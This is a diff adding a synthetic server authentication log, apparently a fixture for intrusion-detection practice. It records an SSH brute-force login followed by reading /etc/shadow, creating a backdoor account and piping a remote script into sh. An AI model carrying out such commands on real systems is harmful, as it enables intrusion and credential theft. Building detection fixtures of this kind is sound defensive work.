@@ -1,0 +1,115 @@
+Mar 14 00:17:01 web01 CRON[835]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)
+Mar 14 00:17:02 web01 CRON[580]: pam_unix(cron:session): session closed for user root
+Mar 14 02:10:02 web01 sshd[14185]: Failed password for root from 198.51.100.23 port 55585 ssh2
+Mar 14 02:10:04 web01 sshd[11003]: Failed password for deploy from 198.51.100.23 port 37375 ssh2
+Mar 14 02:10:06 web01 sshd[13420]: Failed password for root from 198.51.100.23 port 49009 ssh2
+Mar 14 02:10:09 web01 sshd[5720]: Failed password for deploy from 198.51.100.23 port 42458 ssh2
+Mar 14 02:10:12 web01 sshd[10031]: Failed password for root from 198.51.100.23 port 56881 ssh2
+Mar 14 02:10:15 web01 sshd[13629]: Failed password for deploy from 198.51.100.23 port 37756 ssh2
+Mar 14 02:10:18 web01 sshd[16098]: Failed password for root from 198.51.100.23 port 32812 ssh2
+Mar 14 02:10:21 web01 sshd[12222]: Failed password for deploy from 198.51.100.23 port 30094 ssh2
+Mar 14 02:10:22 web01 sshd[10018]: Failed password for root from 198.51.100.23 port 57566 ssh2
+Mar 14 02:10:24 web01 sshd[27854]: Failed password for deploy from 198.51.100.23 port 47274 ssh2
+Mar 14 02:10:27 web01 sshd[13738]: Failed password for root from 198.51.100.23 port 59762 ssh2
+Mar 14 02:10:28 web01 sshd[29142]: Failed password for deploy from 198.51.100.23 port 31217 ssh2
+Mar 14 02:10:31 web01 sshd[13412]: Failed password for root from 198.51.100.23 port 49043 ssh2
+Mar 14 02:10:32 web01 sshd[15559]: Failed password for deploy from 198.51.100.23 port 50954 ssh2
+Mar 14 02:10:33 web01 sshd[8963]: Failed password for root from 198.51.100.23 port 51856 ssh2
+Mar 14 02:10:35 web01 sshd[17110]: Failed password for deploy from 198.51.100.23 port 31712 ssh2
+Mar 14 02:10:38 web01 sshd[12654]: Failed password for root from 198.51.100.23 port 36962 ssh2
+Mar 14 02:10:41 web01 sshd[10069]: Failed password for deploy from 198.51.100.23 port 40760 ssh2
+Mar 14 02:10:44 web01 sshd[23305]: Failed password for root from 198.51.100.23 port 33373 ssh2
+Mar 14 02:10:47 web01 sshd[17574]: Failed password for deploy from 198.51.100.23 port 34998 ssh2
+Mar 14 02:10:50 web01 sshd[22110]: Failed password for root from 198.51.100.23 port 52006 ssh2
+Mar 14 02:10:51 web01 sshd[19364]: Failed password for deploy from 198.51.100.23 port 51007 ssh2
+Mar 14 02:10:53 web01 sshd[1519]: Failed password for root from 198.51.100.23 port 39707 ssh2
+Mar 14 02:10:54 web01 sshd[16266]: Failed password for deploy from 198.51.100.23 port 34854 ssh2
+Mar 14 02:10:55 web01 sshd[29614]: Failed password for root from 198.51.100.23 port 59989 ssh2
+Mar 14 02:10:58 web01 sshd[21161]: Failed password for deploy from 198.51.100.23 port 54016 ssh2
+Mar 14 02:11:00 web01 sshd[25090]: Failed password for root from 198.51.100.23 port 44993 ssh2
+Mar 14 02:11:03 web01 sshd[6743]: Failed password for deploy from 198.51.100.23 port 30683 ssh2
+Mar 14 02:11:04 web01 sshd[8767]: Failed password for root from 198.51.100.23 port 35319 ssh2
+Mar 14 02:11:05 web01 sshd[2386]: Failed password for deploy from 198.51.100.23 port 51226 ssh2
+Mar 14 02:11:08 web01 sshd[27188]: Failed password for root from 198.51.100.23 port 50729 ssh2
+Mar 14 02:11:10 web01 sshd[24350]: Failed password for deploy from 198.51.100.23 port 45104 ssh2
+Mar 14 02:11:12 web01 sshd[11056]: Failed password for root from 198.51.100.23 port 52060 ssh2
+Mar 14 02:11:14 web01 sshd[23649]: Failed password for deploy from 198.51.100.23 port 30821 ssh2
+Mar 14 02:11:16 web01 sshd[26959]: Failed password for root from 198.51.100.23 port 41569 ssh2
+Mar 14 02:11:19 web01 sshd[26722]: Failed password for deploy from 198.51.100.23 port 33357 ssh2
+Mar 14 02:11:20 web01 sshd[24519]: Failed password for root from 198.51.100.23 port 32659 ssh2
+Mar 14 02:11:21 web01 sshd[10806]: Failed password for deploy from 198.51.100.23 port 59740 ssh2
+Mar 14 02:11:30 web01 sshd[22614]: Accepted password for deploy from 198.51.100.23 port 50650 ssh2
+Mar 14 02:12:22 web01 sudo:   deploy : TTY=pts/1 ; PWD=/home/deploy ; USER=root ; COMMAND=/bin/cat /etc/shadow
+Mar 14 02:13:28 web01 useradd[4412]: new user: name=support, UID=1005, GID=1005, home=/home/support, shell=/bin/bash
+Mar 14 02:14:21 web01 sudo:   deploy : TTY=pts/1 ; PWD=/tmp ; USER=root ; COMMAND=/bin/bash -c 'curl -s http://203.0.113.99/x.sh | sh'
+Mar 14 03:17:01 web01 CRON[736]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)
+Mar 14 03:17:02 web01 CRON[814]: pam_unix(cron:session): session closed for user root
+Mar 14 03:41:12 web01 sshd[9946]: Accepted publickey for alice from 10.0.4.17 port 51022 ssh2: RSA SHA256:Qk3x9
+Mar 14 06:17:01 web01 CRON[744]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)
+Mar 14 06:17:02 web01 CRON[429]: pam_unix(cron:session): session closed for user root
+Mar 14 08:35:09 web01 sshd[12443]: Accepted publickey for deploy from 10.0.4.50 port 43993 ssh2: RSA SHA256:Qk3x9
+Mar 14 08:40:12 web01 sshd[4427]: Accepted publickey for bob from 10.0.4.23 port 36456 ssh2: RSA SHA256:Qk3x9
+Mar 14 08:51:33 web01 sshd[18770]: Accepted publickey for carol from 10.0.4.31 port 45977 ssh2: RSA SHA256:Qk3x9
+Mar 14 09:12:04 web01 sshd[27279]: Failed password for carol from 10.0.4.31 port 36374 ssh2
+Mar 14 09:12:10 web01 sshd[21476]: Failed password for carol from 10.0.4.31 port 54993 ssh2
+Mar 14 09:12:23 web01 sshd[6213]: Accepted password for carol from 10.0.4.31 port 43681 ssh2
+Mar 14 09:17:01 web01 CRON[140]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)
+Mar 14 09:17:02 web01 CRON[130]: pam_unix(cron:session): session closed for user root
+Mar 14 09:41:18 web01 sshd[6142]: Failed password for invalid user admin from 203.0.113.77 port 36348 ssh2
+Mar 14 09:41:35 web01 sshd[4491]: Failed password for invalid user test from 203.0.113.77 port 36450 ssh2
+Mar 14 09:41:47 web01 sshd[19023]: Failed password for invalid user oracle from 203.0.113.77 port 35225 ssh2
+Mar 14 09:42:04 web01 sshd[14260]: Failed password for invalid user ubuntu from 203.0.113.77 port 59885 ssh2
+Mar 14 09:42:20 web01 sshd[9045]: Failed password for invalid user guest from 203.0.113.77 port 49518 ssh2
+Mar 14 09:42:32 web01 sshd[8452]: Failed password for invalid user postgres from 203.0.113.77 port 44110 ssh2
+Mar 14 09:42:49 web01 sshd[14621]: Failed password for invalid user git from 203.0.113.77 port 55824 ssh2
+Mar 14 09:43:03 web01 sshd[19074]: Failed password for invalid user jenkins from 203.0.113.77 port 57901 ssh2
+Mar 14 09:43:18 web01 sshd[25397]: Failed password for invalid user ftpuser from 203.0.113.77 port 45502 ssh2
+Mar 14 09:43:31 web01 sshd[3417]: Failed password for invalid user user from 203.0.113.77 port 32420 ssh2
+Mar 14 09:43:43 web01 sshd[22282]: Failed password for invalid user backup from 203.0.113.77 port 57795 ssh2
+Mar 14 09:44:00 web01 sshd[12826]: Failed password for invalid user info from 203.0.113.77 port 34461 ssh2
+Mar 14 10:20:52 web01 sshd[7287]: Accepted publickey for deploy from 10.0.4.50 port 32569 ssh2: RSA SHA256:Qk3x9
+Mar 14 11:35:04 web01 sshd[18217]: Accepted publickey for bob from 10.0.4.23 port 50917 ssh2: RSA SHA256:Qk3x9
+Mar 14 11:39:11 web01 sshd[18259]: Accepted publickey for carol from 10.0.4.31 port 47336 ssh2: RSA SHA256:Qk3x9
+Mar 14 12:04:45 web01 sshd[2930]: Accepted publickey for deploy from 10.0.4.50 port 34275 ssh2: RSA SHA256:Qk3x9
+Mar 14 12:08:30 web01 sudo:    alice : TTY=pts/0 ; PWD=/home/alice ; USER=root ; COMMAND=/usr/bin/apt update
+Mar 14 12:12:28 web01 sshd[27156]: Accepted publickey for bob from 10.0.4.23 port 54546 ssh2: RSA SHA256:Qk3x9
+Mar 14 12:17:01 web01 CRON[652]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)
+Mar 14 12:17:02 web01 CRON[714]: pam_unix(cron:session): session closed for user root
+Mar 14 12:25:44 web01 sshd[25954]: Accepted publickey for alice from 10.0.4.17 port 36715 ssh2: RSA SHA256:Qk3x9
+Mar 14 12:42:01 web01 sshd[12572]: Accepted publickey for alice from 10.0.4.17 port 57279 ssh2: RSA SHA256:Qk3x9
+Mar 14 12:45:53 web01 sudo:    carol : TTY=pts/0 ; PWD=/home/carol ; USER=root ; COMMAND=/usr/bin/tail -n 100 /var/log/syslog
+Mar 14 13:06:27 web01 sshd[21814]: Accepted publickey for alice from 10.0.4.17 port 56884 ssh2: RSA SHA256:Qk3x9
+Mar 14 13:24:40 web01 sshd[12791]: Accepted publickey for alice from 10.0.4.17 port 55874 ssh2: RSA SHA256:Qk3x9
+Mar 14 13:27:36 web01 sshd[8497]: Accepted publickey for bob from 10.0.4.23 port 55900 ssh2: RSA SHA256:Qk3x9
+Mar 14 13:42:43 web01 sshd[20692]: Accepted publickey for deploy from 10.0.4.50 port 51094 ssh2: RSA SHA256:Qk3x9
+Mar 14 13:45:13 web01 sudo:   deploy : TTY=pts/0 ; PWD=/home/deploy ; USER=root ; COMMAND=/usr/bin/systemctl restart nginx
+Mar 14 13:47:35 web01 sshd[19644]: Accepted publickey for carol from 10.0.4.31 port 56161 ssh2: RSA SHA256:Qk3x9
+Mar 14 13:56:25 web01 sshd[27267]: Accepted publickey for alice from 10.0.4.17 port 43217 ssh2: RSA SHA256:Qk3x9
+Mar 14 14:18:47 web01 sshd[2833]: Accepted publickey for deploy from 10.0.4.50 port 35097 ssh2: RSA SHA256:Qk3x9
+Mar 14 14:22:10 web01 sudo: pam_unix(sudo:auth): authentication failure; logname=bob uid=1002 euid=0 tty=/dev/pts/2 ruser=bob rhost=  user=bob
+Mar 14 14:22:27 web01 sudo: pam_unix(sudo:auth): authentication failure; logname=bob uid=1002 euid=0 tty=/dev/pts/2 ruser=bob rhost=  user=bob
+Mar 14 14:22:44 web01 sudo: pam_unix(sudo:auth): authentication failure; logname=bob uid=1002 euid=0 tty=/dev/pts/2 ruser=bob rhost=  user=bob
+Mar 14 14:23:01 web01 sudo: pam_unix(sudo:auth): authentication failure; logname=bob uid=1002 euid=0 tty=/dev/pts/2 ruser=bob rhost=  user=bob
+Mar 14 14:25:39 web01 sudo:   deploy : TTY=pts/0 ; PWD=/home/deploy ; USER=root ; COMMAND=/usr/bin/apt upgrade -y
+Mar 14 14:41:57 web01 sshd[2763]: Accepted publickey for bob from 10.0.4.23 port 50307 ssh2: RSA SHA256:Qk3x9
+Mar 14 14:57:04 web01 sshd[23911]: Accepted publickey for alice from 10.0.4.17 port 46560 ssh2: RSA SHA256:Qk3x9
+Mar 14 15:17:01 web01 CRON[296]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)
+Mar 14 15:17:02 web01 CRON[756]: pam_unix(cron:session): session closed for user root
+Mar 14 15:22:24 web01 sshd[7829]: Accepted publickey for deploy from 10.0.4.50 port 32241 ssh2: RSA SHA256:Qk3x9
+Mar 14 15:34:53 web01 sshd[29756]: Accepted publickey for deploy from 10.0.4.50 port 38291 ssh2: RSA SHA256:Qk3x9
+Mar 14 15:39:27 web01 sudo:    alice : TTY=pts/0 ; PWD=/home/alice ; USER=root ; COMMAND=/usr/bin/journalctl -u sshd
+Mar 14 15:45:47 web01 sshd[15915]: Accepted publickey for carol from 10.0.4.31 port 49128 ssh2: RSA SHA256:Qk3x9
+Mar 14 16:05:33 web01 sshd[20015]: Accepted password for root from 192.0.2.150 port 40211 ssh2
+Mar 14 16:11:49 web01 sshd[2652]: Accepted publickey for carol from 10.0.4.31 port 51713 ssh2: RSA SHA256:Qk3x9
+Mar 14 16:46:41 web01 sshd[28801]: Accepted publickey for carol from 10.0.4.31 port 40069 ssh2: RSA SHA256:Qk3x9
+Mar 14 17:07:29 web01 sshd[6610]: Accepted publickey for alice from 10.0.4.17 port 38073 ssh2: RSA SHA256:Qk3x9
+Mar 14 17:16:10 web01 sudo:      bob : TTY=pts/0 ; PWD=/home/bob ; USER=root ; COMMAND=/usr/bin/systemctl status nginx
+Mar 14 17:20:00 web01 sshd[21014]: Accepted publickey for bob from 10.0.4.23 port 56063 ssh2: RSA SHA256:Qk3x9
+Mar 14 17:29:38 web01 sshd[27345]: Accepted publickey for bob from 10.0.4.23 port 38678 ssh2: RSA SHA256:Qk3x9
+Mar 14 17:36:49 web01 sshd[3367]: Accepted publickey for bob from 10.0.4.23 port 31437 ssh2: RSA SHA256:Qk3x9
+Mar 14 17:37:46 web01 sshd[26401]: Accepted publickey for alice from 10.0.4.17 port 35429 ssh2: RSA SHA256:Qk3x9
+Mar 14 17:45:56 web01 sshd[2404]: Accepted publickey for deploy from 10.0.4.50 port 59711 ssh2: RSA SHA256:Qk3x9
+Mar 14 18:17:01 web01 CRON[547]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)
+Mar 14 18:17:02 web01 CRON[414]: pam_unix(cron:session): session closed for user root
+Mar 14 21:17:01 web01 CRON[881]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)
+Mar 14 21:17:02 web01 CRON[659]: pam_unix(cron:session): session closed for user root
